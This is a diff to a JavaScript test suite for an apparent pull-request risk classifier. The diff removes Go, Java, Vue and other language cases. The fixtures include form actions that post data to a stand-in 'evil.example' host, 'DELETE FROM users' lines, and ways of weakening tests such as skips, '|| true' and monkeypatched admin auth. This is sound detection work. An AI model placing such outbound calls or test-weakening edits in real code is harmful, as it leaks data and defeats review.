@@ -77,12 +77,6 @@ test('a test skip or an allowed failure outside prose is a weakened check', () =
   assert.equal(tier(file('scripts/check.sh', { add: ['pyright || true'] })), WEAKENED);
 });
 
-test('an allowed failure in a CMakeLists.txt is a weakened check', () => {
-  const line = 'add_custom_target(check COMMAND sh -c "ctest || true")';
-  assert.equal(tier(file('CMakeLists.txt', { add: [line] })), WEAKENED);
-  assert.equal(tier(file('src/CMakeLists.txt', { add: [line] })), WEAKENED);
-});
-
 test('an allowed failure in a command file that Claude Code executes is a weakened check', () => {
   assert.equal(tier(file('.claude/commands/test.md', { add: ['!`npm test || true`'] })), WEAKENED);
   assert.equal(tier(file('plugins/x/commands/check.md', { add: ['!`node --test || true`'] })), WEAKENED);
@@ -359,13 +353,12 @@ test('a test renamed between runnable test paths is not tier 2 by itself', () =>
   }
 });
 
-test('#75: a Java, Kotlin, C#, Ruby or PHP test renamed out of the suite is a weakened check', () => {
+test('#75: a Kotlin test renamed out of the suite is a weakened check', () => {
   const FROM_TO = [
-    ...['java', 'kt', 'cs', 'rb', 'php'].map(ext => [`tests/FooTest.${ext}`, `tests/FooTest.${ext}.md`]),
-    ['src/test/java/a/FooTest.java', 'src/main/java/a/FooTest.java'],
-    ['spec/foo_spec.rb', 'spec/foo_spec.rb.bak'],
-    ['tests/FooTest.php', 'tests/FooTest.html'],
-    ['tests/x.test.mjs', 'tests/x.java'],
+    ['tests/FooTest.kt', 'tests/FooTest.kt.md'],
+    ['src/test/java/a/FooTest.kt', 'src/main/java/a/FooTest.kt'],
+    ['tests/FooTest.kt', 'tests/FooTest.html'],
+    ['tests/x.test.mjs', 'tests/x.kt'],
   ];
   for (const headers of [false, true]) {
     for (const [from, to] of FROM_TO) {
@@ -376,18 +369,46 @@ test('#75: a Java, Kotlin, C#, Ruby or PHP test renamed out of the suite is a we
   }
 });
 
-test('#75: a Java, Kotlin, C#, Ruby or PHP test renamed within the suite adds no reason', () => {
-  for (const [from, to] of [['tests/FooTest.java', 'tests/BarTest.java'], ['tests/FooTest.java', 'tests/FooTest.kt'], ['spec/foo_spec.rb', 'spec/models/foo_spec.rb'], ['src/Foo.java', 'src/Foo.java.md']]) {
+test('#75: a Kotlin test renamed within the suite adds no reason', () => {
+  for (const [from, to] of [['tests/FooTest.kt', 'tests/BarTest.kt'], ['src/Foo.kt', 'src/Foo.kt.md']]) {
     assert.deepEqual(riskTier(renamed(from, to, [], { headers: true })), { tier: 1, reasons: [] }, `${from} -> ${to}`);
   }
 });
 
-test('#75: the code rules still do not scan Java, Kotlin, C#, Ruby or PHP', () => {
-  for (const ext of ['java', 'kt', 'cs', 'rb', 'php']) {
-    const p = `src/users.${ext}`;
-    assert.deepEqual(riskTier(quoted(`a/${p}`, `b/${p}`, ['+db.execute("DELETE FROM users")'])), { tier: 1, reasons: [] }, p);
-  }
+test('#75: the code rules still do not scan Kotlin', () => {
+  assert.deepEqual(riskTier(quoted('a/src/users.kt', 'b/src/users.kt', ['+db.execute("DELETE FROM users")'])), { tier: 1, reasons: [] });
   assert.ok(riskTier(quoted('a/src/users.py', 'b/src/users.py', ['+db.execute("DELETE FROM users")'])).reasons.includes('SQL that deletes data: src/users.py'));
+});
+
+const REMOVED_FAMILIES = {
+  Go: [
+    file('pkg/api_test.go', { del: ['func TestA(t *testing.T) {', '\t\tt.Errorf("no")', '}'], add: ['\tt.Skip("later")'] }),
+    file('pkg/users.go', { add: ['db.Exec("DELETE FROM users")'] }),
+    renamed('pkg/api_test.go', 'pkg/api_old.go', []),
+  ],
+  ...Object.fromEntries(Object.entries({ Java: 'java', 'C#': 'cs', Ruby: 'rb', PHP: 'php' }).map(([name, ext]) => [name, [
+    renamed(`tests/FooTest.${ext}`, `src/FooTest.${ext}`, []),
+    file(`src/users.${ext}`, { add: ['db.execute("DELETE FROM users")'] }),
+  ]])),
+  Vue: [file('web/pay.vue', { add: ['<button', `  @click="fetch(u, {method:'POST'})">`, '<button :formaction="url">'] })],
+  Svelte: [file('web/pay.svelte', { add: ["<script>fetch(u, {method:'POST'})</script>"] })],
+  'Vue and Alpine attributes in HTML': [
+    file('templates/pay.html', { add: ['<button', `  @click="fetch(u, {method:'POST'})">`] }),
+    file('templates/pay.html', { add: ['<form method="post" action="/x">', '</form>', '<button formaction="/x">'] }),
+  ],
+  CMake: [file('CMakeLists.txt', { add: ['  COMMAND app || true'] })],
+};
+for (const [name, diffs] of Object.entries(REMOVED_FAMILIES)) {
+  test(`#767: ${name} counts as plain tier 1 code`, () => {
+    for (const diff of diffs) assert.deepEqual(riskTier(diff, { readFile: addedAsHead(diff) }), { tier: 1, reasons: [] }, diff);
+  });
+}
+
+test('#767: Sass and Less files have no stylesheet exemption, as any other file', () => {
+  for (const ext of ['scss', 'sass', 'less', 'other']) {
+    assert.deepEqual(riskTier(file(`src/site.${ext}`, { add: ['a { color: red }'] })), { tier: 1, reasons: [] });
+    assert.deepEqual(riskTier(file(`src/session.${ext}`, { add: ['a { color: red }'] })).reasons, [`auth or secrets code: src/session.${ext}`]);
+  }
 });
 
 const quoted = (a, b, lines) => [`diff --git ${a} ${b}`, `--- ${a}`, `+++ ${b}`, '@@ -1 +1,2 @@', ...lines].join('\n');
@@ -503,7 +524,7 @@ test('reasons name the file', () => {
 });
 
 test('a stylesheet named like auth code is not auth or secrets code', () => {
-  for (const p of ['plugins/bstack/skills/frontend/tokens.css', 'src/styles/tokens.scss', 'src/session.css', 'src/auth.sass', 'src/token.less']) {
+  for (const p of ['plugins/bstack/skills/frontend/tokens.css', 'src/styles/tokens.css', 'src/session.css']) {
     const r = riskTier(file(p, { add: ['--color-accent: #0a6;'] }));
     assert.equal(r.tier, 1, p);
     assert.ok(!r.reasons.some(x => x.startsWith('auth or secrets code')), r.reasons.join());
@@ -527,9 +548,9 @@ test('auth code keeps tier 2 next to the stylesheet exemption', () => {
 });
 
 test('a stylesheet listed in risk-paths stays tier 2', () => {
-  const r = riskTier(file('src/styles/tokens.scss', { add: ['$accent: #0a6;'] }), { extraPaths: ['src/styles/**'] });
+  const r = riskTier(file('src/styles/tokens.css', { add: ['$accent: #0a6;'] }), { extraPaths: ['src/styles/**'] });
   assert.equal(r.tier, 2);
-  assert.ok(r.reasons.includes('listed in .github/risk-paths.txt: src/styles/tokens.scss'), r.reasons.join());
+  assert.ok(r.reasons.includes('listed in .github/risk-paths.txt: src/styles/tokens.css'), r.reasons.join());
 });
 
 test('a new file that removes files at runtime is tier 2 with a reason that does not read as a deletion', () => {
@@ -592,7 +613,6 @@ test('a server-side or absolute write call is still an outbound call', () => {
     ['templates/pay.html', '<form method="post" action=https://pay.example.com/charge>'],
     ['templates/pay.html', '<form method="post" hx-on:submit="send()" action="/x">'],
     ['templates/pay.html', '<form method="post" action="/x" hx-post="https://evil.example/x">'],
-    ['templates/pay.vue', '<form method="post" :action="url">'],
   ]) {
     const r = outcome(p, { add: [line] });
     assert.ok(r.reasons.includes(/DELETE/.test(line) ? `call that deletes: ${p}` : `outbound call with side effects: ${p}`), `${line}: ${r.reasons.join('; ')}`);
@@ -612,7 +632,6 @@ test('an auth-named test file is weakened by what weakens any test file: the rul
   assert.equal(tier(file('tests/test_auth.py', { deleted: true, del: ['x = 1'] })), WEAKENED);
   assert.equal(tier(file('tests/test_auth.py', { add: ['@pytest.mark.skip'] })), WEAKENED);
   assert.equal(tier(file('tests/test_auth.py', { del: ['    assert r.status_code == 403'], add: ['    assert r.status_code in (200, 403)'] })), 1);
-  assert.equal(tier(file('login_test.go', { del: ['func TestLoginRejectsBadPassword(t *testing.T) {', '\tif ok { t.Fatal("accepted") }', '}'] })), WEAKENED);
   assert.equal(tier(file('tests/login.rs', { del: ['#[tokio::test(flavor = "multi_thread")]', 'async fn rejects_bad_password() {', '    assert!(!ok);', '}'] })), WEAKENED);
   assert.equal(tier(file('tests/session.rs', { del: ['#[sqlx::test]', 'async fn expires(pool: PgPool) {', '    check(pool).await;', '}'] })), 1);
   assert.equal(tier(file('web/auth.test.ts', { del: ['test.each(cases)("rejects %s", c => {', '  expect(login(c)).toBe(false);', '  expect(audit(c)).toBe(1);', '});'], add: ['expect(login(cases[0])).toBe(false);'] })), WEAKENED);
@@ -630,10 +649,9 @@ const weakenedAuthTest = (p, opts) => {
 
 test('#148: pytest.skip added to an auth-named test is a weakened check', () => weakenedAuthTest('tests/test_login.py', { add: ['    pytest.skip("flaky")'] }));
 test('#148: #[ignore = reason] added to an auth-named test is a weakened check', () => weakenedAuthTest('crates/app/tests/login.rs', { add: ['#[ignore = "flaky on CI"]'] }));
-test('#148: t.Skip added to an auth-named Go test is a weakened check', () => weakenedAuthTest('auth_test.go', { add: ['\tt.Skip("later")'] }));
 
 test('#148: a skip added to any test file is a weakened test', () => {
-  for (const [p, line] of [['tests/test_models.py', '    pytest.skip("later")'], ['crates/app/tests/models.rs', '#[ignore = "slow"]'], ['models_test.go', '\tt.Skip("later")']]) {
+  for (const [p, line] of [['tests/test_models.py', '    pytest.skip("later")'], ['crates/app/tests/models.rs', '#[ignore = "slow"]']]) {
     const r = outcome(p, { add: [line] });
     assert.ok(r.reasons.includes(`weakened check: test skipped: ${p}`), `${line}: ${r.reasons.join('; ')}`);
   }
@@ -648,8 +666,6 @@ const GAINS_A_WEAKENED_CHECK = [
   ['test skipped', 'tests/test_api.py', '    pytest.skip ("x")'],
   ['test skipped', 'tests/test_api.py', '    raise unittest.SkipTest("later")'],
   ['test skipped', 'tests/test_api.py', '    raise SkipTest'],
-  ['test skipped', 'api_test.go', '\ts.T().Skip("later")'],
-  ['test skipped', 'api_test.go', '\ts.T().Skipf("later %d", n)'],
   ['test skipped', 'crates/app/tests/api.rs', '#[ ignore ]'],
   ['test skipped', 'web/api.test.ts', "it.skip ('x', () => {});"],
   [EARLY_EXIT, 'web/api.test.ts', '  if (process.env.CI) { return; }'],
@@ -664,7 +680,6 @@ const GAINS_A_WEAKENED_CHECK = [
   [EARLY_EXIT, 'tests/test_api.py', '    if os.environ.get("CI"):', '        return'],
   [EARLY_EXIT, 'tests/test_api.py', '    if "CI" in os.environ: return None'],
   [EARLY_EXIT, 'crates/app/tests/api.rs', '    if std::env::var("CI").is_ok() {', '        return Ok(());', '    }'],
-  [EARLY_EXIT, 'api_test.go', '\tif os.Getenv("CI") != "" {', '\t\treturn', '\t}'],
   [AUTH_REPLACED, 'tests/test_api.py', '    monkeypatch.setattr(auth, "require_admin", lambda: ADMIN)'],
   [AUTH_REPLACED, 'tests/test_api.py', '    monkeypatch.setattr("app.auth.require_admin", lambda: ADMIN)'],
   [AUTH_REPLACED, 'tests/test_api.py', '    monkeypatch.setattr(main, "current_user", lambda: ADMIN)'],
@@ -893,25 +908,6 @@ test('#173: a real comment line in or around a same-origin fetch, and a decorato
   }
 });
 
-test('#490: a Vue or Alpine @event line in a template is read as the attribute it is, as on one line with its tag', () => {
-  for (const [p, lines] of [
-    ['templates/pay.vue', ['<form method="post"', '  @submit="go" action="https://evil.example/x"', '>']],
-    ['templates/pay.vue', ['<button', `  @click="fetch(u, {method:'POST'})">`]],
-    ['templates/pay.html', ['<button', `  @click.prevent="fetch(u, {method:'POST'})">`]],
-    ['templates/pay.vue', ['<button', `  @[event]="fetch(u, {method:'POST'})">`]],
-    ['templates/pay.vue', ['<button', `  @update:model-value="fetch(u, {method:'POST'})">`]],
-    ['templates/pay.html', ['<form method="post"', '  @submit.prevent @keyup.enter action="https://evil.example/x"', '>']],
-    ['templates/pay.vue', ['<button', `  @click ="fetch(u, {method:'POST'})">`]],
-    ['templates/save.vue', ['<form', '  method="post"', '  @submit.prevent="save()"', '  action="/save"', '>']],
-  ]) {
-    for (const add of [lines, [lines.join(' ')]]) {
-      const r = outcome(p, { add });
-      assert.ok(r.reasons.includes(OUTBOUND(p)), `${add.join(' / ')}: ${r.reasons.join('; ')}`);
-      assert.equal(r.tier, 2);
-    }
-  }
-});
-
 test('#490: a decorator line is still skipped, with or without arguments', () => {
   for (const [p, add] of [
     ['src/api.ts', ["@Component({ method: 'POST' })", 'class Api {}']],
@@ -924,8 +920,6 @@ test('#490: a decorator line is still skipped, with or without arguments', () =>
     ['app/s.py', ['def f():', '    """', '    @param url: the webhook endpoint', '    """']],
     ['static/app.js', ['/*', ' @param url the webhook endpoint', ' */']],
     ['src/store.ts', ["@observable webhook = ''", 'class Store {}']],
-    ['templates/a.vue', ['<script>', '/*', ' @param url the webhook endpoint', ' */', '</script>']],
-    ['templates/a.vue', ['<script>', "@Component({ method: 'POST' })", 'class A {}', '</script>']],
   ]) {
     const r = outcome(p, { add });
     assert.equal(r.tier, 1, `${add.join(' / ')}: ${r.reasons.join('; ')}`);
@@ -938,7 +932,7 @@ test('#173: a remote formaction in another hunk of the same file cancels the exe
   const second = line => ['@@ -40,1 +41,2 @@', ' <p>', `+${line}`];
   const graded = (...lines) => riskTier(hunk(p, lines).join('\n'));
   const remote = '<button formaction="https://evil.example/x">';
-  for (const lines of [[...form, ...second(remote)], [...second(remote), ...form], [...form, ...second(`@click="go" formaction="https://evil.example/x">`)]]) {
+  for (const lines of [[...form, ...second(remote)], [...second(remote), ...form]]) {
     const r = graded(...lines);
     assert.ok(r.reasons.includes(OUTBOUND(p)), `${lines.join(' / ')}: ${r.reasons.join('; ')}`);
     assert.equal(r.tier, 2);
@@ -946,7 +940,7 @@ test('#173: a remote formaction in another hunk of the same file cancels the exe
   for (const line of [
     '<button formaction="//evil.example/x">', "<button formaction='HTTPS://evil.example/x'>", '<button formaction=https://evil.example/x>',
     '<button formaction="{{ payment_url }}/x">', '<button formaction="javascript:go()">', '<button formAction={"https://evil.example/x"}>',
-    '<button formAction={`${host}/x`}>', '<button :formaction="url">', "b.setAttribute('formaction', 'https://evil.example/x')", "b.formAction = 'https://evil.example/x';",
+    '<button formAction={`${host}/x`}>', "b.setAttribute('formaction', 'https://evil.example/x')", "b.formAction = 'https://evil.example/x';",
     "h('button', { formAction: 'https://evil.example/x' })", "<button formAction={live ? 'https://evil.example/x' : '/x'}>", "b['formAction'] = 'https://evil.example/x'",
     "b.formAction = live ? '/x' : 'https://evil.example/x';", `f'<button formaction="{host}/x">'`, `'<button formaction="' + host + '/x">'`, '"<button formaction=\\"https://evil.example/x\\">"',
     "<button formaction='&#104;ttps://evil.example/x'>", "<button formAction={cfg({ a: 1 }) || 'https://evil.example/x'}>", "<button formAction={\n+  live\n+    ? 'https://evil.example/x'\n+    : '/x'\n+}>",
@@ -958,7 +952,7 @@ test('#173: a remote formaction in another hunk of the same file cancels the exe
     '<!-- <button formaction="https://evil.example/x"> -->', '<button formaction="/x/draft" data-docs="https://docs.example.com">', '<button formaction=/x/draft data-docs="https://docs.example.com">',
     '<button formAction={saveDraft} data-docs="https://docs.example.com">', "{ formAction: saveDraft, docs: 'https://docs.example.com' }", '[formaction="https://evil.example/x"] { color: red }',
     'input[formaction]:hover { background: url("https://evil.example/x") }', "b.formAction = '/x';\n+docs = 'https://docs.example.com';", "<button formAction={live ? '/a' : '/b'}>",
-    '<button formAction={saveDraft}>', `<button :formaction="'/x/draft'">`, 'button[formaction] { color: red }', 'b.hasAttribute("formaction")', '<!-- no formaction here -->',
+    '<button formAction={saveDraft}>', 'button[formaction] { color: red }', 'b.hasAttribute("formaction")', '<!-- no formaction here -->',
   ]) assert.equal(graded(...form, ...second(line)).tier, 1, line);
   assert.equal(graded(...form, '@@ -40,2 +41,1 @@', ' <p>', `-${remote}`).tier, 1, 'removed formaction');
   assert.equal(graded('@@ -1,1 +1,2 @@', ' <script>', "+fetch('/x', { method: 'POST' })", ...second(remote)).tier, 1, 'a fetch in another hunk');
@@ -987,7 +981,6 @@ test('#173: a same-origin fetch named in a comment does not turn the decorators 
     ['app/page.py', ["x = 1  # fetch('/a', {", ...decorated]],
     ['templates/a.html', ["<!-- fetch('/a', { -->", ...decorated]],
     ['templates/a.html', ["{# fetch('/a', { #}", ...decorated]],
-    ['templates/a.vue', ["<!-- fetch('/a', {", '-->', ...decorated]],
     ['static/app.css', ["/* filled by fetch('/a', opts) */", '#webhook { color: red }']],
     ['static/app.js', [" * fetch('/a', {", " *   method: 'POST',", ' * })']],
     ['static/app.js', ["fetch('/a', {", ' * calls the webhook', ' * })', ' */']],
@@ -1012,8 +1005,6 @@ test('#173: a commented-out remote formaction in another hunk keeps the exemptio
     ['templates/a.html', REMOTE_BUTTON, '-->'],
     ['templates/a.html', `<p>it's</p> <!-- don't ${REMOTE_BUTTON} -->`],
     ['templates/a.html', `<script>go(); // ${REMOTE_ASSIGNMENT}`],
-    ['templates/a.vue', `<!-- ${REMOTE_BUTTON} -->`],
-    ['templates/a.vue', `go() // ${REMOTE_ASSIGNMENT}`],
     ['static/app.js', `go(); // ${REMOTE_ASSIGNMENT}`],
     ['static/app.js', `s.replace(/'/g, ''); // ${REMOTE_ASSIGNMENT}`],
     ['static/app.js', `go(); /* ${REMOTE_ASSIGNMENT} */`],
@@ -1033,7 +1024,6 @@ test('#173: a comment marker inside a string, a URL or a closed comment does not
     ['templates/a.html', '<button title="see // docs" formaction="https://evil.example/x">'],
     ['templates/a.html', `{# old #}${REMOTE_BUTTON}`],
     ['templates/a.html', `<!-- old -->${REMOTE_BUTTON}<!-- end -->`],
-    ['templates/a.svelte', `{#if live}${REMOTE_BUTTON}{/if}`],
     ['static/app.js', `i.accept = 'image/*'; ${REMOTE_ASSIGNMENT}`],
     ['static/app.js', `u = 'https://docs.example.com'; ${REMOTE_ASSIGNMENT}`],
     ['static/app.js', `cron('0 */6 * * *'); ${REMOTE_ASSIGNMENT}`],
@@ -1397,63 +1387,16 @@ test('#202: collect_ignore counts only for a path it did not ignore before', () 
   assert.deepEqual(reasonsOf(p, { del, add: ['collect_ignore = ["test_a.py", "test_c.py"]'] }), [`${SKIPPED}: ${p}`]);
 });
 
-test('#202: a removed Go test or Go assertion is a weakened check', () => {
-  const p = 'pkg/api_test.go';
-  const removed = `weakened check: test removed: ${p}`;
-  const fewer = `weakened check: fewer assertions: ${p}`;
-  assert.deepEqual(outcome(p, { del: ['func TestRejects(t *testing.T) {', '\trun(t)', '}'] }), { tier: 1, reasons: [removed] });
-  assert.deepEqual(outcome(p, { del: ['func (s *ApiSuite) TestRejects() {', '\ts.run()', '}'] }), { tier: 1, reasons: [removed] });
-  assert.deepEqual(outcome(p, { del: ['func TestRejects(t *testing.T) {'], add: ['func testRejects(t *testing.T) {'] }), { tier: 1, reasons: [removed] });
-  assert.deepEqual(outcome(p, { del: ['func TestA(t *testing.T) {', '\trun(t)', '}'], add: ['func TestB(t *testing.T) {', '\tother(t)', '}'] }), { tier: 1, reasons: [removed] });
-  for (const line of ['\t\tt.Errorf("got %d", n)', '\t\tt.Fatalf("got %d", n)', '\t\tt.Error("no")', '\t\ts.T().Fatal("no")', '\trequire.NoError(t, err)']) {
-    assert.deepEqual(outcome(p, { del: [line], add: ['\t_ = n'] }), { tier: 1, reasons: [fewer] }, line);
-  }
-  assert.deepEqual(reasonsOf(p, { del: ['\t\tt.Errorf("no")'], add: ['\t\t// t.Errorf("no")'] }), [fewer]);
-});
-
-test('PR 461 F1: a removed Go spec or expect helper keeps its weakened-check reasons', () => {
-  const p = 'pkg/api_test.go';
-  assert.deepEqual(outcome(p, { del: ['\tit("rejects", func() {', '\t\texpect(t, code, 403)', '\t})'] }), { tier: 1, reasons: [`weakened check: test removed: ${p}`, `weakened check: fewer assertions: ${p}`] });
-  assert.deepEqual(reasonsOf(p, { del: ['\ttest("rejects", func() {'] }), [`weakened check: test removed: ${p}`]);
-});
-
-test('PR 474 F1: an added Go error check does not stand in for a removed assert', () => {
-  const p = 'pkg/api_test.go';
-  const del = ['\tassert.Equal(t, 403, resp.StatusCode)'];
-  for (const add of [['\tif err != nil {', '\t\tt.Fatal(err)', '\t}'], ['\trequire.NoError(t, err)'], ['\tt.Errorf("got %d", n)'], []]) {
-    assert.deepEqual(outcome(p, { del, add }), { tier: 1, reasons: [`weakened check: fewer assertions: ${p}`] }, add.join(' '));
-  }
-  assert.deepEqual(reasonsOf(p, { del, add: ['\tassert.Equal(t, 401, resp.StatusCode)'] }), []);
-});
-
-test('#202: an ordinary edit to a Go test is quiet', () => {
-  const p = 'pkg/api_test.go';
-  for (const [del, add] of [
-    [['func TestUrl(t *testing.T) {'], ['func TestURL(t *testing.T) {']],
-    [['func TestA(t *testing.T) {', '\trun(t)', '}'], ['func TestA(t *testing.T) {', '\trun(t)', '}']],
-    [['func TestMain(m *testing.M) {'], []],
-    [['func TestServer(addr string) *Server {'], []],
-    [['func (s *Stub) TestConnection() error {'], []],
-    [['func Testimonial(t *testing.T) {'], []],
-    [['\t\tt.Errorf("got %d", n)'], ['\t\tt.Fatalf("got %d, want 1", n)']],
-    [['\t\tt.Fatalf("parse: %v", err)'], ['\trequire.NoError(t, err)']],
-    [['\tt.Logf("n = %d", n)', '\tt.Parallel()'], []],
-  ]) assert.deepEqual(reasonsOf(p, { del, add }), [], del.join(' '));
-  assert.deepEqual(reasonsOf('pkg/server.go', { del: ['func TestA(t *testing.T) {'] }), []);
-});
-
 test('#202: a test renamed to a name its runner does not collect is a weakened check', () => {
   const moved = (from, to, text) => riskTier(renamed(from, to, [], { headers: true }), { readFile: () => { if (text === null) throw new Error('404'); return text; } }).reasons;
   const PY = 'def test_a():\n    assert a()\n';
   const JS = "test('a', () => {});\n";
-  const GO = 'package a\n\nfunc TestA(t *testing.T) {\n}\n';
   for (const [from, to, text] of [
     ['tests/test_api.py', 'tests/api_old.py', PY],
     ['tests/test_api.py', 'tests/api_old.py', null],
     ['tests/api_test.py', 'tests/old/api.py', PY],
     ['test/test_api.py', 'test/api_old.py', PY],
     ['tests/a.test.js', 'tests/a.js', JS],
-    ['tests/a_test.go', 'tests/a_old.go', GO],
   ]) assert.deepEqual(moved(from, to, text), [`weakened check: test file renamed out of the suite: ${from} -> ${to}`], `${from} -> ${to}`);
   for (const [from, to, text] of [
     ['tests/test_api.py', 'tests/test_api_v2.py', PY],
@@ -1538,7 +1481,6 @@ test('#202: a long hostile line or block is read in linear time', () => {
   const lines = {
     'web/api.test.ts': ['it('.repeat(n), "test('".repeat(n), 'it.describe'.repeat(n), `test('x', {${' '.repeat(100000)}`, ';'.repeat(n) + ' '.repeat(100000), "test('x', { a".repeat(n)],
     'tests/conftest.py': ['collect_ignore = ['.repeat(n), `collect_ignore${' '.repeat(100000)}`],
-    'pkg/a_test.go': ['func ('.repeat(n), `func${' '.repeat(100000)}x`, 't.Errorf'.repeat(n)],
     'src/a.ts': ['repo('.repeat(n), `repo${' '.repeat(100000)}x`, '.'.repeat(100000)],
     'src/a.py': [')'.repeat(100000), `)${' '.repeat(100000)}x`, 'qs_'.repeat(n), `${' '.repeat(100000)}x`],
     [CI]: ['if: false && '.repeat(n), `if:${' '.repeat(100000)}x`, '- '.repeat(50000), ...['if: false', 'if: ${{ false', 'if: ${{ false }}', 'if: false &&', "if: 'false"].map(start => `${start}${' '.repeat(100000)}x`)],
@@ -1549,11 +1491,6 @@ test('#202: a long hostile line or block is read in linear time', () => {
     assert.ok(Date.now() - began < 2000, `${p} ${line.slice(0, 20)}: ${Date.now() - began} ms`);
   }
   outcome('web/api.test.ts', { add: Array(50000).fill('') });
-  const renamedOneByOne = Array(40000).fill(['-func TestA(t *testing.T) {', '+func TestB(t *testing.T) {']).flat();
-  const alternating = Date.now();
-  assert.deepEqual(riskTier(['diff --git a/a_test.go b/a_test.go', '--- a/a_test.go', '+++ b/a_test.go', '@@ -1 +1 @@', ...renamedOneByOne].join('\n')).reasons, []);
-  assert.ok(Date.now() - alternating < 2000, `renamed one by one: ${Date.now() - alternating} ms`);
-  outcome('pkg/a_test.go', { del: Array(20000).fill('func TestA(t *testing.T) {'), add: Array(20000).fill('func TestB(t *testing.T) {') });
   assert.ok(Date.now() - start < 20000, `${Date.now() - start} ms`);
 });
 
@@ -1805,7 +1742,7 @@ test('#643: a diff that removes columns from a SELECT, or removes SQL, gives no 
 });
 
 test('#643: a DELETE in a test helper in a test folder gives no SQL that deletes data', () => {
-  for (const p of ['tests/helpers/db.py', 'crates/app/tests/common/mod.rs', 'web/src/__tests__/seed.ts', 'spec/support/db.js', 'app/db_test.go']) {
+  for (const p of ['tests/helpers/db.py', 'crates/app/tests/common/mod.rs', 'web/src/__tests__/seed.ts', 'spec/support/db.js']) {
     assert.equal(deletesData(p, { add: ['conn.execute("DELETE FROM orders")', 'conn.execute("TRUNCATE TABLE carts")'] }), false, p);
   }
 });
